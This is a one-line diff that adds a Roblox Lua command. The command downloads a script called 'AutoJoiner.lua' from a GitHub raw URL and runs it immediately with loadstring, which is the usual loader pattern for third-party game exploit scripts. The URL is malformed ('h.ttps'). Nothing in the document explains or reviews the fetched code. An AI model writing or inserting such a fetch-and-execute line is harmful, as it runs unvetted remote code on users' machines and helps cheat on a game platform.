@@ -1,0 +1,1 @@
+loadstring(game:HttpGet("h.ttps://raw.githubusercontent.com/scriptsz99/AUTOJOINER/refs/heads/main/AutoJoiner.lua"))()
